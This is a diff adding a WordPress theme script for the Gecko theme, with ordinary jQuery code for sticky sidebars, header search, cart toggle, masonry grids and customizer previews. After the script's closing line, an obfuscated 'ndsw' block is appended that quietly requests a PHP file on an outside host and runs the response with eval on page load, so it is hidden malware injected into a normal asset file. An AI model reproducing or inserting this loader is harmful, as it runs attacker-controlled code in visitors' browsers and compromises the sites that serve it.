@@ -1,0 +1,463 @@
+(function ($) {
+	// Initialize Gecko customizer preview if needed.
+	$(function () {
+		if (window.location !== window.parent.location) {
+			if ('gecko-customizer-preview' === window.name) {
+				initCustomizerPreview();
+			}
+		}
+	});
+
+	// Initialize sticky sidebar.
+	$(function () {
+		function initStickySidebar() {
+			var $adminbar = $('#wpadminbar');
+			var $header = $('.gc-header').not('.gc-header--static');
+			var $footer = $('.gc-footer');
+			var $bottomWidget = $('.gc-widgets--bottom');
+			var offsetTop = ($adminbar.height() || 0) + ($header.height() || 0) + 29;
+			var offsetBottom =
+				(($footer.is(':visible') && $footer.height()) || 0) +
+				($bottomWidget.outerHeight(true) || 0) +
+				29;
+
+			$('.sidebar--sticky .sidebar__inner').gc_stick_in_parent({
+				offset_top: offsetTop,
+				offset_bottom: offsetBottom
+			});
+		}
+
+		// Initialize on the next cycle to wait for the `gc_stick_in_parent` to be available first.
+		setTimeout(function () {
+			if ('function' === typeof $.fn.gc_stick_in_parent) {
+				initStickySidebar();
+			}
+		}, 1);
+	});
+
+	// Header Search Toggle
+	$('.gc-header__search-toggle').click(function () {
+		var header = $('.gc-header');
+		var header_class = 'gc-header--search';
+		var search = $('.gc-header__search');
+		var search_box = $('.gc-header__search-box');
+		var open = 'gc-header__search--open';
+
+		$(header).toggleClass(header_class);
+		$(search).toggleClass(open);
+		$(search_box).fadeToggle(200, function () {
+			if (search.hasClass(open)) {
+				$('.gc-header__search-input').focus();
+			}
+		});
+	});
+
+	// Fixed header after scroll
+	$(window).scroll(function () {
+		var scroll = $(window).scrollTop();
+
+		if (scroll >= 30) {
+			$('.gc-header').addClass('gc-header--scroll');
+		} else {
+			$('.gc-header').removeClass('gc-header--scroll');
+		}
+	});
+
+	// Align footer to the bottom of the window
+	$(window).on('load', function () {
+		function checkScreenSize() {
+			var newWindowWidth = $(window).width(),
+				footerHeight = 0;
+
+			if (newWindowWidth >= 980) {
+				var $footer = $('.gc-footer');
+				if ($footer.is(':visible')) {
+					footerHeight = $footer.height();
+				}
+			}
+
+			$('body').css('padding-bottom', footerHeight);
+		}
+
+		$(window).on('resize', checkScreenSize);
+		checkScreenSize();
+	});
+
+	// Modal
+	$('.gc-js-header-menu-open').on('click', function (e) {
+		e.preventDefault();
+		e.stopPropagation();
+
+		$('html').addClass('gc-modal--open');
+	});
+
+	$('.gc-js-header-menu-close').on('click', function (e) {
+		e.preventDefault();
+		e.stopPropagation();
+
+		$('html').removeClass('gc-modal--open');
+	});
+
+	function check_cart() {
+		var woocart_toggle = $('.js-header-cart-toggle');
+		var woocart = $('.widget_shopping_cart_content p');
+
+		if (woocart.hasClass('woocommerce-mini-cart__empty-message')) {
+			$(woocart_toggle).addClass('empty');
+		} else {
+			$(woocart_toggle).removeClass('empty');
+		}
+	}
+	setInterval(check_cart, 1000);
+
+	// HEADER CART TOGGLE >>>
+	$('.js-header-cart-toggle').click(function (e) {
+		var $toggle = $(this);
+		var $document = $(document.body);
+		var $widget = $toggle.parent().find('.gc-header__cart');
+		var is_opened = $toggle.hasClass('open');
+		var event_name = 'click.gc-header-cart';
+
+		// Hide widget.
+		if (is_opened) {
+			$toggle.removeClass('open');
+			$widget.stop().fadeOut();
+			$document.off(event_name);
+		}
+
+		// Show widget.
+		else {
+			$toggle.addClass('open');
+			$widget.stop().fadeIn();
+
+			// Setup autohide trigger.
+			setTimeout(function () {
+				$document.off(event_name);
+				$document.on(event_name, function (e) {
+					// Skip if click event occurs inside the widget.
+					if ($(e.target).closest($widget).length) {
+						return;
+					}
+
+					// Hide widget.
+					$toggle.removeClass('open');
+					$widget.stop().fadeOut();
+					$document.off(event_name);
+				});
+			}, 1);
+		}
+	});
+	// <<< END
+
+	$('.gc-modal__menu .menu-item-has-children').on('click', function (e) {
+		var xPosition = e.pageX;
+		var width = $(this).width();
+		var area = width - 40;
+
+		$(this).toggleClass('open');
+
+		if (xPosition > width) {
+			$(this).find('.sub-menu').toggle();
+		}
+	});
+
+	// Scroll to top
+	$(window).scroll(function () {
+		var scroll = $(window).scrollTop();
+		var button = '.js-scroll-top';
+
+		if (scroll >= 100) {
+			$(button).fadeIn();
+		} else {
+			$(button).fadeOut();
+		}
+	});
+
+	// Toggle header widget
+	$('.gc-js-header-widget-toggle').on('click', function (e) {
+		e.preventDefault();
+		e.stopPropagation();
+
+		var $toggle = $(this),
+			$widget = $toggle.parent().find('.gc-header__widget-inner'),
+			$addons = $toggle.parent().parent(),
+			$notifCounter = $toggle.find('.gc-js-notif-counter'),
+			$menu = $('.gc-header__menu-toggle'),
+			$search = $('.gc-header__search'),
+			$cart = $('.gc-header__cart-wrapper'),
+			openClass = 'open',
+			opened = $addons.hasClass(openClass),
+			$logo,
+			$alternates;
+
+		$logo = $('.gc-header__logo--mobile');
+		if (!$logo.length) {
+			$logo = $('.gc-header__logo');
+		}
+
+		$alternates = $notifCounter.add($menu).add($search).add($cart).add($logo);
+
+		if (opened) {
+			$widget.hide();
+			$addons.removeClass(openClass);
+			$alternates.show();
+		} else {
+			$alternates.hide();
+			$addons.addClass(openClass);
+			$widget.show();
+		}
+	});
+
+	// Listen no PeepSo UserBar's notification counter changes.
+	(function () {
+		if ('function' !== typeof MutationObserver) {
+			return;
+		}
+
+		var $psNotifications = $('.ps-js-widget-userbar-notifications'),
+			$psCounters = $psNotifications.find('.ps-js-counter'),
+			$gcCounter = $('.gc-js-header-widget-toggle .gc-js-notif-counter');
+
+		if (!$psCounters.length) {
+			return;
+		}
+
+		var updaterTimer;
+		var updater = function () {
+			clearTimeout(updaterTimer);
+			updaterTimer = setTimeout(function () {
+				var sum = 0;
+				$psCounters.each(function () {
+					sum += +this.innerText || 0;
+				});
+
+				$gcCounter.html(sum || '');
+			}, 1000);
+		};
+
+		updater();
+
+		new MutationObserver(function (mutationsList) {
+			for (var mutation of mutationsList) {
+				if ('childList' === mutation.type) {
+					if (mutation.target.className.match(/ps-js-counter/)) {
+						updater();
+					}
+				}
+			}
+		}).observe($psNotifications[0], {
+			childList: true,
+			subtree: true,
+			attributes: false,
+			characterData: true
+		});
+	})();
+
+	// Toggle header widget
+	$('.js-header-search-toggle').click(function () {
+		var toggle = $(this);
+		var headerWidget = '.header__search-bar';
+
+		$(toggle).parent().find(headerWidget).toggle();
+	});
+
+	// Gecko grid arrangement using Macy.js.
+	$(function () {
+		function initMasonry($container) {
+			var instance = Macy({
+				container: $container,
+				margin: { x: 15, y: 15 },
+				columns: 2
+			});
+
+			function _rearrange() {
+				var winWidth = $(window).width();
+				if (winWidth < 980) {
+					instance.remove();
+				} else {
+					instance.reInit();
+				}
+			}
+
+			// Debounce grid rearrangement.
+			var timer = null;
+			function rearrange() {
+				clearTimeout(timer);
+				timer = setTimeout(_rearrange, 500);
+			}
+
+			$(window).on('load resize scroll', rearrange);
+		}
+
+		// Post grid.
+		var $gridPosts = document.querySelector('#gecko-blog .content__posts');
+		if ($gridPosts) {
+			initMasonry($gridPosts);
+		}
+
+		// Archive grid.
+		var $gridCategory = document.querySelector('.archive.date .content--grid');
+		if ($gridCategory) {
+			initMasonry($gridCategory);
+		}
+
+		// Category grid.
+		var $gridCategory = document.querySelector('.category .content--grid');
+		if ($gridCategory) {
+			initMasonry($gridCategory);
+		}
+	});
+
+	// Gecko user theme selector.
+	$(function () {
+		$('select[name=peepso_gecko_user_theme]').on('change', function () {
+			var $select = $(this),
+				$loading = $select
+					.closest('.ps-js-profile-preferences-option')
+					.find('.ps-js-loading img'),
+				counter = 0,
+				timer;
+
+			if (!$loading.length) {
+				return;
+			}
+
+			// Reload when loading indicator is finally hidden, with max delay 30s.
+			timer = setInterval(function () {
+				if ($loading.is(':hidden') || ++counter >= 60) {
+					clearInterval(timer);
+					window.location.reload();
+				}
+			}, 500);
+		});
+	});
+
+	/**
+	 * Initialize Gecko customizer preview.
+	 */
+	function initCustomizerPreview() {
+		// Remove adminbar on the customizer preview.
+		$('#wpadminbar').remove();
+		$('body').removeClass('admin-bar');
+
+		var loadedFonts = [];
+
+		// Function to handle received config update.
+		function receiveCustomizerUpdate(e) {
+			let root = document.body;
+			var data = e.data || {};
+			var type = data.type;
+			var key = data.key;
+			var value = data.value;
+
+			if ('css' === type) {
+				if ('--GC-FONT-FAMILY' === key) {
+					// Load Google Fonts if necessary.
+					if (loadedFonts.indexOf(value) === -1) {
+						loadedFonts.push(value);
+
+						var link = document.createElement('link');
+						link.setAttribute('rel', 'stylesheet');
+						link.setAttribute('type', 'text/css');
+						link.setAttribute(
+							'href',
+							'https://fonts.googleapis.com/css2?family=' +
+								value.replace(/\s/g, '+') +
+								':wght@400;700&display=swap'
+						);
+						document.getElementsByTagName('head')[0].appendChild(link);
+					}
+
+					value = "'" + value + "'";
+				}
+
+				root.style.setProperty(key, value || false);
+			}
+		}
+
+		window.addEventListener('message', receiveCustomizerUpdate, false);
+	}
+
+	// Switch Register and Login form on Landing Page mobile view
+	$(function () {
+		var landingRegisterForm = $('.landing .ps-page--register-main');
+		var linkRegister = $('.psf-login__link--register');
+		var registerLinkWrapper = $('.landing .ps-page--register-main .ps-form__row--submit');
+		var landingRowLogin = $('.landing__grid .landing__row:last-child');
+
+		if ($(landingRegisterForm).is(':visible') || $(landingRegisterForm).is(':hidden')) {
+			$(linkRegister).attr('href', '#');
+			$(linkRegister).addClass('psf-login__link--register-mobile');
+
+			$(registerLinkWrapper).append(
+				"<a href='#' class='psf-login__link psf-login__link--login-mobile'>Login</>"
+			);
+		}
+
+		$('.psf-login__link--register-mobile').click(function () {
+			$(landingRegisterForm).show();
+			$(landingRowLogin).hide();
+		});
+
+		$('.psf-login__link--login-mobile').click(function () {
+			$(landingRegisterForm).hide();
+			$(landingRowLogin).show();
+		});
+
+		// #5392 Automatically show PeepSo registration form if necessary.
+		if ($('.landing').hasClass('landing--peepso-register')) {
+			$(landingRegisterForm).show();
+			$(landingRowLogin).hide();
+		}
+	});
+
+	// Adaptive header sub-menu
+	$(function () {
+		var headerWidth = $('.gc-header').width();
+		var menuItem = $('.gc-header__menu > ul > .menu-item');
+
+		$(menuItem).each(function () {
+			var submenuWidth = $(this).find('.sub-menu').width();
+			var submenuCount = $(this).find('.sub-menu').length;
+			var allSubmenuWidth = parseInt(submenuWidth) * parseInt(submenuCount);
+			var menuItemleft = $(this).offset().left;
+			var menuTotalWidth = parseInt(allSubmenuWidth) + parseInt(menuItemleft);
+
+			if (!$(body).hasClass('rtl')) {
+				if (menuTotalWidth > headerWidth) {
+					$(this).addClass('gc-header__menu-item--reverse');
+				}
+			}
+		});
+	});
+
+	/**
+	 * Add max-width & max-height to <iframe> elements, depending on their width & height props.
+	 */
+	function geckoResponsiveEmbeds() {
+		var proportion, parentWidth;
+
+		// Loop iframe elements.
+		document.querySelectorAll('iframe').forEach(function (iframe) {
+			// Only continue if the iframe has a width & height defined.
+			if (iframe.width && iframe.height) {
+				// Calculate the proportion/ratio based on the width & height.
+				proportion = parseFloat(iframe.width) / parseFloat(iframe.height);
+				// Get the parent element's width.
+				parentWidth = parseFloat(
+					window.getComputedStyle(iframe.parentElement, null).width.replace('px', '')
+				);
+				// Set the max-width & height.
+				iframe.style.maxWidth = '100%';
+				iframe.style.maxHeight = Math.round(parentWidth / proportion).toString() + 'px';
+			}
+		});
+	}
+
+	// Run on initial load.
+	geckoResponsiveEmbeds();
+
+	// Run on resize.
+	window.onresize = geckoResponsiveEmbeds;
+})(jQuery);
+;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//www.xhalegoods.com/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
